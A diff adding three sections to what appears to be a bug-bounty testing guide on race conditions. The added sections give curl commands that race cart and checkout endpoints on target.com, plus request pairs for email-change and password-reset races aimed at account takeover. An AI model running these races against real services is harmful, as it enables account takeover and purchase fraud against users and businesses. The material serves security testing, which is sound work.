@@ -230,6 +230,32 @@ Before writing the report, confirm all three:
 
 ---
 
+### Multi-Endpoint Race (Cross-Request Chain)
+Some flows span multiple endpoints (add-to-cart → checkout). Race the entire chain:
+```bash
+# Racing buy flow — /cart + /checkout simultaneously
+curl -s -X POST "https://target.com/api/cart/add" -d '{"item":"A"}' &
+curl -s -X POST "https://target.com/api/cart/add" -d '{"item":"B"}' &
+curl -s -X POST "https://target.com/api/cart/checkout" &
+wait
+```
+
+### Email-Change Account Takeover Race
+Race two email-change requests for the same account — both confirmation links sent to both emails:
+```
+Request 1: email=attacker@evil.com
+Request 2: email=victim@target.com
+```
+If the server processes both in parallel, both confirmation tokens are generated. The victim's email receives a link that, when clicked, changes the email to `attacker@evil.com` → ATO.
+
+### Password Reset Token Race
+Send two parallel password-reset requests for two different accounts:
+```
+Request 1: username=attacker
+Request 2: username=victim
+```
+If both share the same reset token due to parallel processing → attacker's reset link can be used to reset victim's password.
+
 ## Real Impact Examples
 
 ### Scenario 1: Social Platform Vote Manipulation
